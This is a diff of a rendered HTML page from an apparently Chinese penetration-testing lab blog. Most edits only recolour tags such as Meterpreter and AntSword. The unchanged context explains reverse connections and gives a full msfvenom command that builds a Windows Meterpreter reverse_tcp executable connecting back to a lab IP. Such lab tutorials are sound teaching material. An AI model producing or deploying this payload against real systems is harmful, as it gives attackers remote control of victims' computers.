@@ -184,14 +184,14 @@
             
             <span class="tag">
                 
-                <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #00bcd4">
+                <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #ffa2c4">
                     渗透测试
                 </a>
             </span>
             
             <span class="tag">
                 
-                <a href="/tags/Meterpreter/" style="color: #ff7d73">
+                <a href="/tags/Meterpreter/" style="color: #03a9f4">
                     Meterpreter
                 </a>
             </span>
@@ -205,14 +205,14 @@
             
             <span class="tag">
                 
-                <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="color: #ffa2c4">
+                <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="color: #00bcd4">
                     一句话木马
                 </a>
             </span>
             
             <span class="tag">
                 
-                <a href="/tags/%E8%9A%81%E5%89%91/" style="color: #00bcd4">
+                <a href="/tags/%E8%9A%81%E5%89%91/" style="color: #ff7d73">
                     蚁剑
                 </a>
             </span>
@@ -229,6 +229,8 @@
 <h2 id="一、为什么用反向连接"><a href="#一、为什么用反向连接" class="headerlink" title="一、为什么用反向连接"></a>一、为什么用反向连接</h2><p>远程控制分正向和反向。正向是攻击者主动去连被控端，可一旦被控端在 NAT 后面、或者有防火墙挡着，就连不上。</p>
 <p>反向反过来：<strong>被控端主动连攻击者</strong>，攻击机只要有一个能访问的地址和一个监听端口就行。所以实际渗透基本都是用反向连接。</p>
 <p>本实验用的 <code>windows/meterpreter/reverse_tcp</code> 就是这个思路：被控端连上来之后，攻击机再把 Meterpreter 的完整功能模块（stage）传过去。</p>
+<span id="more"></span>
+
 <h2 id="二、生成被控端"><a href="#二、生成被控端" class="headerlink" title="二、生成被控端"></a>二、生成被控端</h2><pre><code class="language-bash">msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.15.128 LPORT=5000 -f exe -o payload.exe
 </code></pre>
 <p>输出里两个数字值得注意：<code>Payload size: 355 bytes</code> 是 shellcode 本身，<code>Final size of exe file: 7168 bytes</code> 是加上 PE 头之后的成品。</p>
